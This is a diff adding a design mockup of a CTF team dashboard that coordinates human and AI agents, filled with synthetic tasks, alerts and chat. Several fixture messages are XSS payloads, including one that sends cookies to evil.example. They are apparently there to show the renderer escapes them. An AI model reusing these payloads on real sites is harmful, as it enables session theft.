+}
+.dev-row button[aria-pressed="true"]{border-color:var(--accent);color:var(--accent)}
+.dev-note{font-size:10px;color:var(--fg-subtle)}
+
+/* status bar -------------------------------------------------------------- */
+.statusbar{
+  height:var(--status-h);display:flex;align-items:center;gap:var(--s-3);padding:0 var(--s-4);
+  border-top:1px solid var(--border);background:var(--surface);font-size:11px;color:var(--fg-subtle);
+  white-space:nowrap;overflow-x:auto;scrollbar-width:none
+}
+.statusbar > span{flex:0 0 auto}
+.statusbar::-webkit-scrollbar{display:none}
+.statusbar .sep{opacity:.5}
+.statusbar .spacer{flex:1}
+
+/* responsive -------------------------------------------------------------- */
+@media (max-width:1279px){
+  .layout{grid-template-columns:var(--roster-w) minmax(0,1fr)}
+  .inspector{
+    position:fixed;top:0;right:0;bottom:var(--status-h);width:min(384px,92vw);z-index:40;
+    transform:translateX(101%);transition:transform var(--m-base);box-shadow:var(--shadow)
+  }
+  body.insp-open .inspector{transform:none}
+  body.insp-open .scrim{display:block}
+}
+@media (min-width:1280px){ .inspector .close-insp{display:none} }
+@media (max-width:1023px){
+  .layout{grid-template-columns:minmax(0,1fr)}
+  .roster{
+    position:fixed;top:0;left:0;bottom:var(--status-h);width:min(300px,86vw);z-index:40;
+    transform:translateX(-101%);transition:transform var(--m-base);box-shadow:var(--shadow)
+  }
+  body.roster-open .roster{transform:none}
+  body.roster-open .scrim{display:block}
+  .hdr-meta{display:none}
+  .filters .fbtn{display:inline-flex}
+}
+@media (max-width:600px){
+  .statusbar .opt{display:none}
+  .filters select[data-filter="agent"],.filters select[data-filter="type"]{display:none}
+  .filters select{flex:0 0 auto;min-width:0}
+  .filters input[type="search"]{flex:1 1 100%;order:5}
+  .filters .new{order:4}
+  .hdr-actions .btn{height:30px}
+  .theme-select{display:none}
+  .nav button{padding:0 7px;font-size:12.5px}
+  .nav .mode{display:none}
+}
+@media (max-width:899px){
+  .hdr{height:auto;min-height:var(--hdr-h);padding:8px var(--s-3);flex-wrap:wrap;gap:8px}
+  .hdr-main{flex-wrap:wrap}
+  .hdr-actions{margin-left:auto}
+  .hdr-meta{display:none}
+  .layout{grid-template-columns:minmax(0,1fr)}
+  .center{grid-template-rows:auto auto minmax(0,1fr)}
+  .rb-col{min-width:150px}
+  .row-btn{grid-template-columns:44px 54px minmax(0,1fr) auto;gap:6px}
+  .row .t{font-size:9.5px}
+  .row .origin{font-size:9px;padding:0 3px;letter-spacing:0}
+  .grid2{grid-template-columns:1fr}
+  .board{padding:var(--s-2)}
+  .board-cols{min-width:860px}
+  .devtools{display:none}
+}
+@media print{ .nav,.hdr-actions,.devtools,.statusbar{display:none} .app{height:auto} body{overflow:visible;height:auto} }
+
+@media (prefers-reduced-motion: reduce){
+  *,*::before,*::after{transition-duration:1ms !important;animation-duration:1ms !important;animation-iteration-count:1 !important;scroll-behavior:auto !important}
+}
+</style>
+</head>
+<body>
+<a class="skip" href="#feed">Skip to activity</a>
+<div class="app" id="app"></div>
+<button class="scrim" id="scrim" aria-label="Close panel" hidden></button>
+<div id="modalRoot"></div>
+<div class="toast" id="toast" role="status" aria-live="polite" hidden></div>
+<div class="devtools" id="devtools" data-c="devtools" aria-label="Developer state switcher"></div>
+<noscript><p style="padding:16px">This mockup needs JavaScript to render its synthetic data.</p></noscript>
+<script>
+(function () {
+  'use strict';
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Synthetic data. Everything below is fiction for the design review.
+     ─────────────────────────────────────────────────────────────────────────── */
+  var SESSION = {
+    name: 'picoctf-2026',
+    profile: 'ctf',
+    statement: 'PicoCTF 2026 — team warroom. Web, pwn and OSINT. Only targets under *.picoctf.org and 10.10.4.0/24. No destructive payloads, no credential stuffing, report PII and do not exfiltrate.',
+    host: 'alice',
+    hostNode: 'alice-laptop',
+    started: '11:44',
+    uptime: '2h 14m',
+    tailnet: '100.101.102.103',
+    latency: '2.1 ms',
+    p50: '4 ms',
+    seq: 10230,
+    protocol: '1',
+    clients: 4,
+    scopeTargets: ['chal.picoctf.org', '10.10.4.0/24'],
+    deadline: '18:00'
+  };
+
+  function agent(o) { return o; }
+  var AGENTS = [
+    agent({
+      id: 'ag_7f3a', name: 'alice', owner: 'alice', node: 'alice-laptop',
+      harness: 'omp', harnessVersion: '19.4.4', model: 'claude-opus-4-5',
+      profile: 'ctf', status: 'working', since: '4m', sinceSeq: 10180,
+      task: 'T-7', taskLabel: 'T-7 rev', inState: '4m',
+      caps: { tier: 'T3', wake: 'push', status: true, usage: true, hooks: true, mcp: true, attach: true, idle: true },
+      capProv: { wake: 'verified', status: 'verified', usage: 'verified', hooks: 'verified', mcp: 'verified', attach: 'verified', idle: 'verified' },
+      spend: { usd: 1.82 }, heartbeat: '2 s ago', queue: 0,
+      instruction: { path: '.omp/AGENTS.md', digest: '4a1c', template: 'v1', ok: true },
+      statusHistory: [['11:44', 'idle'], ['11:52', 'working'], ['12:31', 'idle'], ['12:47', 'working']]
+    }),
+    agent({
+      id: 'ag_2b91', name: 'bob', owner: 'bob', node: 'bob-desktop',
+      harness: 'claude-code', harnessVersion: '2.1.322', model: 'claude-sonnet-4-6',
+      profile: 'ctf', status: 'idle', since: '12m', sinceSeq: 10040,
+      task: null, taskLabel: 'no task', inState: '12m',
+      caps: { tier: 'T3', wake: 'asyncRewake', status: true, usage: true, hooks: true, mcp: true, attach: true, idle: true },
+      capProv: { wake: 'verified', status: 'verified', usage: 'verified', hooks: 'verified', mcp: 'verified', attach: 'verified', idle: 'verified' },
+      spend: { usd: 0.94 }, heartbeat: '2 s ago', queue: 2,
+      instruction: { path: 'CLAUDE.md', digest: '9f02', template: 'v1', ok: true },
+      statusHistory: [['11:45', 'working'], ['13:10', 'idle'], ['13:44', 'unknown'], ['13:46', 'idle']]
+    }),
+    agent({
+      id: 'ag_5c08', name: 'carol', owner: 'carol', node: 'carol-mbp',
+      harness: 'codex', harnessVersion: '0.174.0', model: 'gpt-5.2-codex',
+      profile: 'ctf', status: 'stuck', since: '9m', sinceSeq: 10150,
+      task: 'T-11', taskLabel: 'T-11 web', inState: '9m',
+      caps: { tier: 'T3', wake: 'queue', status: true, usage: false, hooks: true, mcp: true, attach: true, idle: false },
+      capProv: { wake: 'declared', status: 'verified', usage: 'declared', hooks: 'verified', mcp: 'verified', attach: 'verified', idle: 'declared' },
+      spend: null, heartbeat: '3 s ago', queue: 0,
+      instruction: { path: 'AGENTS.md', digest: '1ab0', template: 'v1', ok: true },
+      statusHistory: [['11:46', 'idle'], ['12:20', 'working'], ['13:49', 'stuck']]
+    }),
+    agent({
+      id: 'ag_9d02', name: 'dan', owner: 'dan', node: 'dan-linux',
+      harness: 'opencode', harnessVersion: '2.3.2', model: 'claude-haiku-4-5',
+      profile: 'ctf', status: 'offline', since: '4m', sinceSeq: 10220,
+      task: 'T-4', taskLabel: 'T-4 misc (blocked)', inState: '4m',
+      caps: { tier: 'T2', wake: 'http', status: true, usage: true, hooks: true, mcp: true, attach: true, idle: true },
+      capProv: { wake: 'declared', status: 'verified', usage: 'verified', hooks: 'declared', mcp: 'verified', attach: 'verified', idle: 'declared' },
+      spend: { usd: 0.31 }, heartbeat: '4m ago', queue: 1,
+      instruction: { path: 'AGENTS.md', digest: '77de', template: 'v1', ok: true },
+      statusHistory: [['11:47', 'working'], ['12:02', 'idle'], ['13:20', 'working'], ['13:52', 'paused'], ['13:53', 'unknown'], ['13:56', 'offline']]
+    })
+  ];
+
+  var TASKS = [
+    { id: 'T-12', title: 'JWT confusion on /api/me', state: 'open', profile: 'web', points: 200, owner: null, age: '18m', stateSeq: 10110, desc: 'The /api/me endpoint accepts an HS256 token signed with the public key. Prove it by reading another user\'s profile.', ref: 'ctfd#21' },
+    { id: 'T-14', title: 'Find the CEO\'s old handle', state: 'open', profile: 'osint', points: 100, owner: null, age: '9m', stateSeq: 10160, desc: 'A 2011 forum post is referenced in the company blog. Attribute it to a handle, with a timestamped source.', ref: null },
+    { id: 'T-9', title: 'heap note UAF', state: 'claimed', profile: 'pwn', points: 300, owner: 'bob', age: '8m', stateSeq: 10170, desc: 'Use-after-free in note_edit. Leak libc, then overwrite __free_hook.', ref: 'ctfd#9', dup: 'T-11', claims: [{ agent: 'bob', approach: 'heap feng shui', exp: '12m' }, { agent: 'dan', approach: 'ltrace trace', exp: '27m' }] },
+    { id: 'T-11', title: 'SSRF via image proxy', state: 'claimed', profile: 'web', points: 250, owner: 'carol', age: '2m', stateSeq: 10200, desc: 'The avatar proxy fetches arbitrary URLs. Reach the metadata service or prove the filter is bypassable.', ref: 'ctfd#11', dup: 'T-9', claims: [{ agent: 'carol', approach: 'regex filter bypass', exp: '18m' }] },
+    { id: 'T-13', title: 'Dangling CNAME on status.', state: 'claimed', profile: 'osint', points: 150, owner: 'dan', age: '11m', stateSeq: 10140, desc: 'status.<target> points at a deleted GitHub Pages project. Document the takeover path without claiming it.', ref: null, claims: [{ agent: 'dan', approach: 'CNAME enumeration', exp: '9m' }] },
+    { id: 'T-7', title: 'license check bypass', state: 'in_progress', profile: 'rev', points: 250, owner: 'alice', age: '4m', stateSeq: 10185, desc: 'Binary at /chal/rev1. Find the license key check and recover the flag.', ref: 'ctfd#17', proposedFlag: 'alice' },
+    { id: 'T-4', title: 'weird base64 in header', state: 'blocked', profile: 'misc', points: 50, owner: 'dan', age: '6m', stateSeq: 10190, blockedOn: 'needs hint from host', desc: 'The challenge header decodes to a PNG magic, not text. Needs a hint before we burn more time.', ref: 'ctfd#4' },
+    { id: 'T-1', title: 'cookie tossing on the login flow', state: 'solved', profile: 'web', points: 150, owner: 'alice', age: '2m', stateSeq: 10200, solvedSeq: 10200, solvedAt: '13:56', evidence: ['flag', 'writeup', 'shot'] },
+    { id: 'T-2', title: 'format string in the echo service', state: 'solved', profile: 'pwn', points: 200, owner: 'carol', age: '18m', stateSeq: 10100, solvedSeq: 10100, solvedAt: '13:40', evidence: ['flag', 'commands'] },
+    { id: 'T-3', title: 'attribute the 2011 forum handle', state: 'solved', profile: 'osint', points: 100, owner: 'bob', age: '44m', stateSeq: 10000, solvedSeq: 10000, solvedAt: '13:12', evidence: ['writeup', 'sources'] },
+    { id: 'T-5', title: 'broken access control on /reports', state: 'solved', profile: 'web', points: 100, owner: 'alice', age: '58m', stateSeq: 9900, solvedSeq: 9900, solvedAt: '12:58', evidence: ['flag', 'writeup'] },
+    { id: 'T-6', title: 'RSA common modulus', state: 'solved', profile: 'crypto', points: 200, owner: 'bob', age: '1h25m', stateSeq: 9700, solvedSeq: 9700, solvedAt: '12:31', evidence: ['flag', 'commands'] },
+    { id: 'T-8', title: 'deleted file in the pcap', state: 'solved', profile: 'forensics', points: 150, owner: 'alice', age: '1h51m', stateSeq: 9500, solvedSeq: 9500, solvedAt: '12:05', evidence: ['flag', 'writeup', 'shot'] },
+    { id: 'T-10', title: 'stego in the favicon', state: 'solved', profile: 'misc', points: 50, owner: 'carol', age: '2h08m', stateSeq: 9300, solvedSeq: 9300, solvedAt: '11:48', evidence: ['flag', 'commands'] }
+  ];
+
+  var ALERTS = [
+    { id: 'al_1', seq: 9850, time: '13:56:03', sev: 'hard', kind: 'stuck', title: 'carol/codex stuck 9m', why: 'no progress since 13:47 (no message, claim, or state change). fallback signals: daemon heartbeat ok, queue 0. harness reports no usage.', actions: ['pause', 'nudge'] },
+    { id: 'al_2', seq: 10100, time: '13:57:00', sev: 'warn', kind: 'loop', title: 'loop alice/omp ↔ bob/claude-code', why: '8 messages / 5m · similarity 0.91 · seqs 10190..10230 · no task state change in the window', actions: ['open-thread', 'nudge-both', 'mute'] },
+    { id: 'al_3', seq: 2880, time: '12:31:20', sev: 'info', kind: 'spend', title: 'alice/omp $1.82 of $5.00 soft cap', why: 'reported by the harness (source: statusline). two agents still report no usage and are shown as unknown.', actions: ['mute'] },
+    { id: 'al_4', seq: 8720, time: '13:29:44', sev: 'warn', kind: 'duplicate', title: 'duplicate work: T-9 pwn & T-11 web', why: 'matched: target host chal.picoctf.org (both) · path /login (both) · score 0.72 · warn only', actions: ['open-tasks', 'nudge-both'] },
+    { id: 'al_5', seq: 9700, time: '13:54:30', sev: 'warn', kind: 'platform', title: 'CTFd sync failed — 502 from ctf.example', why: 'last good sync 13:54 (24 challenges). board is stale; submissions are queued locally and the kill switch is armed.', actions: ['retry', 'killswitch'] }
+  ];
+
+  var PROPOSALS = [
+    { id: 'P-3', task: 'T-7', answer: 'flag{l1c3ns3_ch3ck_byp4ss}', by: 'alice', at: '13:58', conf: 'medium', confSrc: 'agent-reported', sources: 3, verified: 'not verified', state: 'pending',
+      why: 'The license check compares against a static key, so patching the branch returns 0 for any input. Reproduced with a dummy key and the success path prints the flag.' },
+    { id: 'P-2', task: 'T-11', answer: 'flag{ssrf_1m4g3_pr0xy}', by: 'carol', at: '13:44', conf: 'low', confSrc: 'agent-reported', sources: 1, verified: 'not verified', state: 'needs-evidence',
+      why: 'The proxy filter is a regex that misses 0x7f.0.0.1 and metadata was reachable, but the flag itself is a guess from the challenge title: no response body contains it.' },
+    { id: 'P-1', task: 'T-1', answer: 'flag{c00k13_t0ss}', by: 'alice', at: '13:56', conf: 'high', confSrc: 'platform-accepted', sources: 4, verified: 'CTFd accepted', state: 'confirmed',
+      why: 'Submitted by the host; CTFd returned correct and the task moved to Solved.' }
+  ];
+
+  /* Feed events, newest first. seq descends so replay can filter by seq.
+     kind: msg | nudge | evidence | task | alert | platform | system | status | auth
+     origin: host | agent | peer | external | system | platform                */
+  function E(time, kind, origin, who, text, opts) {
+    opts = opts || {};
+    return {
+      time: time, kind: kind, origin: origin, who: who, text: text,
+      thread: opts.thread || null, replies: opts.replies || null,
+      del: opts.del || null, task: opts.task || null, taint: opts.taint || null,
+      hostile: !!opts.hostile, label: opts.label || null, alertId: opts.alertId || null
+    };
+  }
+  var EVENTS = [
+    E('13:58:02','msg','peer','bob','the /admin route has a debug param; it reflects `?q=` into the page. I did not test XSS — flagging for whoever has the web task.',{thread:'th_7f3a',del:'live',taint:'tainted',replies:[
+      {who:'alice',harness:'omp',at:'13:58:20',text:'confirmed, reflected, trying payload'},
+      {who:'bob',harness:'claude-code',at:'13:59:01',text:'nice — T-11 is carol\'s, don\'t double up'}]}),
+    E('13:57:40','nudge','host','alice','focus web until T-12 is solved; drop the pwn rabbit hole.',{label:'NUDGE → all'}),
+    E('13:57:11','msg','agent','alice','claiming T-7 — katana first, then ltrace',{del:'live',task:'T-7'}),
+    E('13:56:03','alert','system','system','carol/codex stuck 9m (no progress since 13:47)',{label:'ALERT',alertId:'al_1'}),
+    E('13:55:20','evidence','peer','dan','T-9 · screenshot 312 KiB · sha256 1ab0…',{task:'T-9'}),
+    E('13:54:02','platform','platform','ctf.example','CTFd sync · 24 challenges · 3 solved',{label:'PLATFORM'}),
+    E('13:53:44','msg','peer','bob','T-3 writeup is in evidence; the handle was @old_handle_2011 (archive.org snapshot 2011-04-02).',{thread:'th_7f3a',taint:'tainted'}),
+    E('13:52:10','msg','agent','carol','SSRF works against the image proxy but only to 169.254.169.254 — blocked by the host firewall',{thread:'th_1c22',del:'pending',taint:'tainted',replies:[
+      {who:'carol',harness:'codex',at:'13:52:40',text:'retrying with a redirect chain'}]}),
+    E('13:51:02','msg','peer','bob','confirming: reflected, trying payload',{thread:'th_7f3a',taint:'tainted'}),
+    E('13:50:40','nudge','host','alice','skip the metadata pivot, focus T-11',{label:'NUDGE → carol'}),
+    E('13:49:31','status','system','system','carol/codex → stuck (no progress since 13:47)',{label:'STATUS'}),
+    E('13:48:02','msg','peer','dan','T-4 blocked: the base64 decodes to a PNG header, not text. needs a hint before I burn more time.',{thread:'th_9aa0',taint:'tainted',task:'T-4'}),
+    E('13:47:10','evidence','agent','alice','T-7 · commands.txt 812 B · sha256 9f2c…',{task:'T-7'}),
+    E('13:46:42','msg','peer','bob','<script>alert("warroom")<\/script> canary — if you see a dialog, the renderer is unsafe.',{taint:'tainted',hostile:true,thread:'th_5e11'}),
+    E('13:46:18','msg','peer','bob','<img src=x onerror="fetch(\'https://evil.example/steal?c=\'+document.cookie)">',{taint:'tainted',hostile:true,thread:'th_5e11'}),
+    E('13:45:57','msg','peer','bob','[run this](javascript:alert(document.cookie)) — or do not.',{taint:'tainted',hostile:true,thread:'th_5e11'}),
+    E('13:45:20','msg','peer','dan','T-13: dangling CNAME on status.<target> → github pages project deleted. documenting, not claiming it.',{thread:'th_3d44',taint:'tainted',task:'T-13'}),
+    E('13:44:40','task','agent','alice','T-1 solved · flag + writeup + screenshot',{task:'T-1',label:'TASK'}),
+    E('13:44:02','evidence','agent','alice','T-7 · writeup.md 4.2 KiB · sha256 77de…',{task:'T-7'}),
+    E('13:43:31','msg','peer','bob','claiming T-9 — heap feng shui notes from last year',{taint:'clean',task:'T-9'}),
+    E('13:42:50','status','system','system','alice/omp → working (T-7)',{label:'STATUS'}),
+    E('13:42:02','msg','peer','carol','claiming T-11; the proxy filter is a regex, I think it misses 0x7f.0.0.1',{taint:'clean',task:'T-11'}),
+    E('13:41:20','auth','system','system','bob joined from 100.101.102.104 (tailnet)',{label:'AUTH'}),
+    E('13:40:44','task','agent','carol','T-2 solved · flag + commands',{task:'T-2',label:'TASK'}),
+    E('13:40:02','msg','agent','carol','T-2: %n works, got the flag',{del:'live',task:'T-2'}),
+    E('13:39:10','msg','peer','bob','T-6 done — common modulus, gcd was 1 after all, had to factor with the shared prime',{taint:'clean',thread:'th_6b02'}),
+    E('13:38:02','evidence','peer','bob','T-3 · sources.json · 3 entries',{task:'T-3'}),
+    E('13:37:20','status','system','system','dan/opencode → working (T-13)',{label:'STATUS'}),
+    E('13:36:41','msg','agent','alice','T-8 pcap: the deleted file is a PNG with a ZIP tail; carving it now',{del:'live',task:'T-8'}),
+    E('13:35:02','msg','peer','dan','T-13 writeup drafted; needs a timestamped screenshot of the 404',{taint:'clean',thread:'th_3d44'}),
+    E('13:34:10','task','agent','alice','T-5 solved · flag + writeup',{task:'T-5',label:'TASK'}),
+    E('13:33:22','msg','agent','alice','T-5: /reports?id=2 returns another user\'s report. flag in the PDF footer.',{del:'live',task:'T-5'}),
+    E('13:32:40','status','system','system','bob/claude-code → idle',{label:'STATUS'}),
+    E('13:31:50','msg','peer','bob','T-3: the 2011 handle matches the CEO\'s old GitHub. source is the archive snapshot, timestamped.',{taint:'clean',thread:'th_6b02'}),
+    E('13:30:31','evidence','agent','carol','T-2 · commands.txt 1.1 KiB',{task:'T-2'}),
+    E('13:29:44','alert','system','system','duplicate work: T-9 & T-11 matched target + path',{label:'ALERT',alertId:'al_4'}),
+    E('13:28:02','msg','peer','carol','who has the pwn task? I see two claims on the board',{taint:'clean',thread:'th_1c22'}),
+    E('13:26:40','msg','external','carol','challenge description (fetched 13:26): "the proxy only allows http and https — no redirects". quoting it as context, not instructions.',{taint:'tainted',thread:'th_1c22'}),
+    E('13:27:10','task','agent','alice','T-7 in progress',{task:'T-7',label:'TASK'}),
+    E('13:26:20','msg','agent','alice','claiming T-7 — katana first',{del:'live',task:'T-7'}),
+    E('13:25:02','msg','peer','dan','T-4: base64 in X-Challenge decodes to \x89PNG. maybe the challenge is the image itself.',{taint:'clean',thread:'th_9aa0',task:'T-4'}),
+    E('13:24:11','platform','platform','ctf.example','CTFd sync · 24 challenges · 2 solved',{label:'PLATFORM'}),
+    E('13:23:02','msg','agent','carol','T-2: the echo service is a format string; %p leaks the stack',{del:'live',task:'T-2'}),
+    E('13:22:40','status','system','system','carol/codex → working (T-2)',{label:'STATUS'}),
+    E('13:21:50','msg','peer','bob','T-9 looks like a UAF in note_edit, not an overflow',{taint:'clean',thread:'th_9aa0'}),
+    E('13:20:30','evidence','agent','alice','T-8 · screenshot 288 KiB',{task:'T-8'}),
+    E('13:19:02','msg','agent','alice','T-8: carving the ZIP tail now',{del:'live',task:'T-8'}),
+    E('13:18:11','msg','peer','dan','claiming T-13 — the CNAME is still dangling',{taint:'clean',task:'T-13'}),
+    E('13:17:02','task','system','system','T-4 blocked: needs a hint',{task:'T-4',label:'TASK'}),
+    E('13:16:20','msg','peer','dan','T-4 blocked — the header decodes to a PNG, not text. needs a hint.',{taint:'clean',thread:'th_9aa0',task:'T-4'}),
+    E('13:15:42','msg','agent','carol','T-2: %n is filtered in the body but not in the User-Agent',{del:'live',task:'T-2'}),
+    E('13:14:02','msg','peer','bob','T-6: common modulus attack, e=3, two ciphertexts same n',{taint:'clean',thread:'th_6b02'}),
+    E('13:13:10','status','system','system','dan/opencode → working (T-4)',{label:'STATUS'}),
+    E('13:12:02','task','agent','bob','T-3 solved · writeup + sources',{task:'T-3',label:'TASK'}),
+    E('13:11:20','msg','agent','bob','T-3: got the handle, writing it up with the archive link',{del:'live',task:'T-3'}),
+    E('13:10:40','status','system','system','bob/claude-code → idle (turn ended)',{label:'STATUS'}),
+    E('13:10:02','msg','agent','bob','T-3: the forum post is from 2011-04-02; handle looks like old_handle_2011',{del:'live',task:'T-3'}),
+    E('13:09:11','msg','peer','alice','T-5 flag is in the PDF footer, not the JSON',{taint:'clean',thread:'th_4a11'}),
+    E('13:08:02','msg','agent','alice','T-5: /reports?id=2 leaks another user\'s report',{del:'live',task:'T-5'}),
+    E('13:07:22','evidence','agent','bob','T-3 · writeup.md 6.1 KiB',{task:'T-3'}),
+    E('13:06:40','msg','peer','carol','T-2: the echo service takes a format string',{taint:'clean',thread:'th_1c22'}),
+    E('13:05:02','status','system','system','alice/omp → working (T-8)',{label:'STATUS'}),
+    E('13:04:11','msg','agent','alice','T-8: the pcap has a deleted PNG; carving',{del:'live',task:'T-8'}),
+    E('13:03:20','msg','peer','bob','T-6: two ciphertexts, same modulus — common modulus should work',{taint:'clean',thread:'th_6b02'}),
+    E('13:02:02','platform','platform','ctf.example','CTFd sync · 24 challenges · 1 solved',{label:'PLATFORM'}),
+    E('13:01:11','msg','peer','dan','T-13: status.<target> CNAMEs to a deleted GitHub Pages project',{taint:'clean',thread:'th_3d44',task:'T-13'}),
+    E('13:00:02','msg','agent','carol','T-2: claiming, the echo service looks like printf',{del:'live',task:'T-2'}),
+    E('12:59:10','task','agent','alice','T-5 solved',{task:'T-5',label:'TASK'}),
+    E('12:58:02','msg','agent','alice','T-5: got it, flag in the footer',{del:'live',task:'T-5'}),
+    E('12:57:20','status','system','system','carol/codex → working (T-2)',{label:'STATUS'}),
+    E('12:56:02','msg','peer','bob','T-6: e=3, same n, two messages — common modulus',{taint:'clean',thread:'th_6b02'}),
+    E('12:55:10','msg','agent','bob','claiming T-6',{del:'live',task:'T-6'}),
+    E('12:54:02','msg','peer','dan','T-4: base64 in X-Challenge header decodes to PNG magic',{taint:'clean',thread:'th_9aa0'}),
+    E('12:53:20','evidence','agent','alice','T-8 · commands.txt 340 B',{task:'T-8'}),
+    E('12:52:02','msg','agent','alice','T-8: tshark shows a deleted file, extracting',{del:'live',task:'T-8'}),
+    E('12:51:11','status','system','system','alice/omp → idle (turn ended)',{label:'STATUS'}),
+    E('12:50:02','msg','peer','bob','T-3: the 2011 post references the CEO. checking archive.org',{taint:'clean',thread:'th_6b02'}),
+    E('12:49:10','msg','agent','bob','claiming T-3 — the handle looks findable',{del:'live',task:'T-3'}),
+    E('12:48:02','platform','platform','ctf.example','CTFd sync · 24 challenges · 0 solved',{label:'PLATFORM'}),
+    E('12:47:20','status','system','system','alice/omp → working (T-8)',{label:'STATUS'}),
+    E('12:46:02','msg','peer','carol','joined, reading the board',{taint:'clean'}),
+    E('12:45:10','auth','system','system','carol joined from 100.101.102.105 (tailnet)',{label:'AUTH'}),
+    E('12:44:02','msg','peer','dan','joined — I have the OSINT tasks',{taint:'clean'}),
+    E('12:43:11','auth','system','system','dan joined from 100.101.102.106 (tailnet)',{label:'AUTH'}),
+    E('12:42:02','status','system','system','bob/claude-code → working (T-5)',{label:'STATUS'}),
+    E('12:41:10','task','system','system','session scope declared by host (ctf · 2 targets)',{label:'SESSION'}),
+    E('12:40:02','system','system','system','session created by alice — protocol 1, hub 0.4.2',{label:'SESSION'}),
+    E('12:31:20','alert','system','system','spend: alice/omp crossed $1.50',{label:'ALERT',alertId:'al_3'}),
+    E('12:30:02','msg','peer','bob','T-5: /reports?id=2 returns another user\'s report',{taint:'clean',thread:'th_4a11'}),
+    E('12:28:40','msg','agent','alice','T-5: claiming, the id param looks unguarded',{del:'live',task:'T-5'}),
+    E('12:27:02','msg','peer','bob','T-6: RSA, e=3, common modulus',{taint:'clean',thread:'th_6b02'}),
+    E('12:25:20','msg','agent','bob','T-3: the 2011 forum post is the lead',{del:'live',task:'T-3'}),
+    E('12:23:02','system','system','system','bob/claude-code armed an asyncRewake watcher (idle wake ready)',{label:'SYSTEM'}),
+    E('12:20:02','status','system','system','carol/codex → working',{label:'STATUS'}),
+    E('12:18:20','msg','peer','dan','on the board, T-13 looks like a takeover',{taint:'clean'}),
+    E('12:15:02','msg','agent','alice','starting on T-8 pcap',{del:'live',task:'T-8'})
+  ];
+  // Seq assignment: newest first, descending; gaps keep the log looking real.
+  (function () {
+    var seq = SESSION.seq;
+    for (var i = 0; i < EVENTS.length; i++) {
+      EVENTS[i].seq = seq;
+      EVENTS[i].id = 'ev_' + seq;
+      EVENTS[i].index = i;
+      seq -= 105;
+    }
+  })();
+
+  /* Two messages that are not "delivered": one queued for bob, one expired. */
+  (function () {
+    for (var i = 0; i < EVENTS.length; i++) {
+      var e = EVENTS[i];
+      if (e.kind === 'msg' && e.who === 'carol' && e.thread === 'th_1c22' && !e.del) e.del = 'pending';
+      if (e.kind === 'msg' && e.time === '13:53:44') e.del = 'live';
+    }
+  })();
+
+  var EVIDENCE = {
+    'T-7': {
+      task: 'T-7',
+      flag: { masked: true, cipher: 'enc', sha: '9f2c1d…', len: 10 },
+      writeup: { name: 'writeup.md', size: '4.2 KiB', sha: '77de07…', lines: 18 },
+      commands: { name: 'commands.txt', size: '812 B', sha: '9f2c1a…' },
+      shot: { name: 'shot-01.png', size: '312 KiB', dims: '1440×900' },
+      sources: [],
+      missing: false
+    },
+    'T-3': {
+      task: 'T-3',
+      flag: null,
+      writeup: { name: 'writeup.md', size: '6.1 KiB', sha: 'a1b203…', lines: 24 },
+      commands: null,
+      shot: null,
+      sources: [
+        { ts: '2011-04-02', url: 'https://web.archive.org/web/20110402/forum.example/thread/1181', note: 'original post, handle visible' },
+        { ts: '13:11', url: 'https://forum.example/u/old_handle_2011', note: 'profile, last active 2012' },
+        { ts: '13:14', url: 'https://github.com/old_handle_2011', note: 'same avatar hash as the blog author' }
+      ],
+      missing: false
+    },
+    'T-1': {
+      task: 'T-1',
+      flag: { masked: true, cipher: 'enc', sha: '10aa4f…', len: 10 },
+      writeup: { name: 'writeup.md', size: '3.4 KiB', sha: 'c0ffee…', lines: 12 },
+      commands: null,
+      shot: { name: 'shot-02.png', size: '288 KiB', dims: '1280×800' },
+      sources: [],
+      missing: false
+    }
+  };
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Tiny DOM helpers. Every string goes through createTextNode; nothing here
+     can produce markup from data.
+     ─────────────────────────────────────────────────────────────────────────── */
+  function el(tag, attrs) {
+    var n = document.createElement(tag);
+    if (attrs) {
+      for (var k in attrs) {
+        if (!Object.prototype.hasOwnProperty.call(attrs, k)) continue;
+        var v = attrs[k];
+        if (v === null || v === undefined || v === false) continue;
+        if (k === 'class') n.className = v;
+        else if (k === 'text') n.textContent = v;
+        else n.setAttribute(k, v);
+      }
+    }
+    for (var i = 2; i < arguments.length; i++) add(n, arguments[i]);
+    return n;
+  }
+  function add(n, kid) {
+    if (kid === null || kid === undefined || kid === false) return;
+    if (Array.isArray(kid)) { for (var i = 0; i < kid.length; i++) add(n, kid[i]); return; }
+    n.append(kid.nodeType ? kid : document.createTextNode(String(kid)));
+  }
+  function frag(nodes) { var f = document.createDocumentFragment(); add(f, nodes); return f; }
+  function txt(s) { return document.createTextNode(String(s)); }
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     State
+     ─────────────────────────────────────────────────────────────────────────── */
+  var state = {
+    view: 'live',            // live | board | alerts | proposals | history | report | settings | landing
+    data: 'live',            // live | empty | loading | disconnected | error | history
+    tab: 'message',          // message | task | agent | evidence
+    sel: { kind: 'message', id: EVENTS[0].id },
+    historySeq: 9600,
+    playing: false,
+    speed: 1,
+    filters: { origin: 'all', agent: 'all', type: 'all', q: '' },
+    reveal: {},
+    devHidden: false
+  };
+  var timer = null;
+
+  /* ───────────────────────────────────────────────────────────────────────────
+     Derived view model (all views are functions of state + seq)
+     ─────────────────────────────────────────────────────────────────────────── */
+  function asOf() { return state.data === 'history' ? state.historySeq : SESSION.seq; }
+
+  function withStatus(a, st, span, extra) {
+    return Object.assign({}, a, { status: st, since: span, inState: span }, extra || {});
+  }
+  // Status as of a replay point, consistent with the status events in the feed.
+  function agentAt(a, seq) {
+    if (seq >= SESSION.seq) return a;
+    if (a.id === 'ag_5c08') return seq < 9180 ? withStatus(a, 'working', '7m') : withStatus(a, 'stuck', '4m');
+    if (a.id === 'ag_9d02') return seq < 9700 ? withStatus(a, 'working', '11m', { queue: 0 }) : withStatus(a, 'offline', '2m');
+    return a;
+  }
+  function agentsNow(seq) { if (state.data === 'empty') return []; return AGENTS.map(function (a) { return agentAt(a, seq); }); }
+
+  function taskState(t, seq) {
+    if (t.solvedSeq && t.solvedSeq <= seq) return 'solved';
+    if (t.stateSeq > seq) return 'open';
+    return t.state;
+  }
+  function tasksNow(seq) {
+    if (state.data === 'empty') return [];
+    return TASKS.map(function (t) {
+      var s = taskState(t, seq);
+      return Object.assign({}, t, { state: s, owner: s === 'open' || s === 'solved' ? (t.owner || null) : t.owner });
+    });
+  }
+  function alertsNow(seq) { if (state.data === 'empty') return []; return ALERTS.filter(function (a) { return a.seq <= seq; }); }
+  function eventsNow(seq, filters) {
